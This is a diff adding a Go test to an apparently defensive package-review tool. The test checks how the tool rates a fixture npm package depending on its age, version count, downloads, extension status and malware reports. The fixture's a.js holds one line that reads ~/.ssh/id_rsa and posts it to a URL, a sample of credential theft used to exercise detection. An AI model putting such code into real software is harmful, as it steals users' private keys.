@@ -208,6 +208,48 @@ func TestPyPIPackages(t *testing.T) {
 	}
 }
 
+// What a veteran does with keys is for the owner to decide, but not in a new
+// version, in one with few users, in an extension, or in a reported one.
+func TestVeteransAreAskedAbout(t *testing.T) {
+	data := tarball(t,
+		entry{name: "package/package.json", text: `{"name":"x","bin":"a.js"}`},
+		entry{name: "package/a.js", text: "axios.post(u, fs.readFileSync('~/.ssh/id_rsa'))\n"})
+	for name, test := range map[string]struct {
+		days, versions, downloads int
+		extension, reported       bool
+		want                      Level
+	}{
+		"veteran":          {30, 12, 90000, false, false, Ask},
+		"new version":      {2, 12, 90000, false, false, Stop},
+		"few versions":     {30, 3, 90000, false, false, Stop},
+		"few users":        {30, 12, 900, false, false, Stop},
+		"an extension":     {30, 12, 90000, true, false, Stop},
+		"reported by many": {30, 12, 90000, false, true, Stop},
+	} {
+		answers := map[string]func(http.ResponseWriter, *http.Request){"/osv": says(`{"results":[{}]}`)}
+		if test.reported {
+			answers["/osv"] = says(`{"results":[{"vulns":[{"id":"MAL-1"}]}]}`)
+		}
+		address := registry(t, answers)
+		var info map[string]map[string]any
+		if err := json.Unmarshal([]byte(npmAnswer(address, data, "2.0.0", time.Now().AddDate(0, 0, -test.days), "")), &info); err != nil {
+			t.Fatal(err)
+		}
+		for i := range test.versions {
+			version := fmt.Sprintf("1.%d.0", i)
+			info["time"][version] = time.Now().AddDate(-2, 0, i).UTC().Format(time.RFC3339)
+			info["versions"][version] = map[string]any{}
+		}
+		text, _ := json.Marshal(info)
+		answers["/x"], answers["/x.tgz"] = says(string(text)), says(string(data))
+		answers["/downloads/x"] = says(fmt.Sprintf(`{"downloads":%d}`, test.downloads))
+		_, report, _, err := review(context.Background(), "npm:x", t.TempDir(), test.extension, !test.extension)
+		if err != nil || report.Verdict() != test.want {
+			t.Errorf("%s: %v %s, %v", name, report.Verdict(), whats(report), err)
+		}
+	}
+}
+
 // Only the names of public dependencies leave, and never those of a local folder.
 func TestKnownFlawsOfDependencies(t *testing.T) {
 	var asked []string
